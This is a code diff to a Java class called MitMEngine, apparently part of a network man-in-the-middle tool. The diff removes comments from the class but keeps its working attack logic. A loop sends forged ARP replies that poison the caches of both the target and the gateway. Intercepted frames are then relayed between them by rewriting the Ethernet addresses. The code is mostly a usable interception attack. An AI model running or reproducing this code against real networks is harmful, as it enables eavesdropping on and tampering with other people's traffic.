@@ -64,16 +64,16 @@ public class MitMEngine {
                 Inet4Address gatewayIpAddr = (Inet4Address) InetAddress.getByName(this.gatewayIp);
 
                 while (active) {
-                    // Poison Target: "I am the Gateway"
+                    
                     sendArpReply(spoofHandle, myMacAddr, gatewayIpAddr, targetMacAddr, targetIpAddr);
                     
-                    // Poison Gateway: "I am the Target"
+                    
                     sendArpReply(spoofHandle, myMacAddr, targetIpAddr, gatewayMacAddr, gatewayIpAddr);
                     
-                    Thread.sleep(1500); // 1.5 seconds between blasts
+                    Thread.sleep(1500); 
                 }
                 
-                // Attack stopped, completely clean up ARP caches!
+                
                 System.err.println("Restoring proper ARP caches to network...");
                 sendArpReply(spoofHandle, gatewayMacAddr, gatewayIpAddr, targetMacAddr, targetIpAddr);
                 sendArpReply(spoofHandle, targetMacAddr, targetIpAddr, gatewayMacAddr, gatewayIpAddr);
@@ -97,7 +97,7 @@ public class MitMEngine {
     public void forwardPacket(byte[] rawFrame, String srcMacStr, String dstMacStr, String dstIpStr) {
         if (!active || spoofHandle == null || !spoofHandle.isOpen()) return;
 
-        // Only forward packets meant for our MAC but destined for another IP
+        
         if (!dstMacStr.equalsIgnoreCase(this.myMac) || dstIpStr.equals(this.myIp)) {
             return;
         }
@@ -106,25 +106,25 @@ public class MitMEngine {
             MacAddress newDstMac;
             MacAddress newSrcMac = MacAddress.getByName(this.myMac);
 
-            // Target -> Gateway direction
+            
             if (srcMacStr.equalsIgnoreCase(this.targetMac)) {
                 newDstMac = MacAddress.getByName(this.gatewayMac);
             } 
-            // Gateway -> Target direction (make sure IP matches Target IP)
+            
             else if (srcMacStr.equalsIgnoreCase(this.gatewayMac) && dstIpStr.equals(this.targetIp)) {
                 newDstMac = MacAddress.getByName(this.targetMac);
             } else {
-                return; // Irrelevant traffic
+                return; 
             }
 
-            // Rewrite Ethernet headers
+            
             byte[] forwardedFrame = rawFrame.clone();
             System.arraycopy(newDstMac.getAddress(), 0, forwardedFrame, 0, 6);
             System.arraycopy(newSrcMac.getAddress(), 0, forwardedFrame, 6, 6);
 
             spoofHandle.sendPacket(forwardedFrame);
         } catch (Exception e) {
-            // Drop silently
+            
         }
     }
 
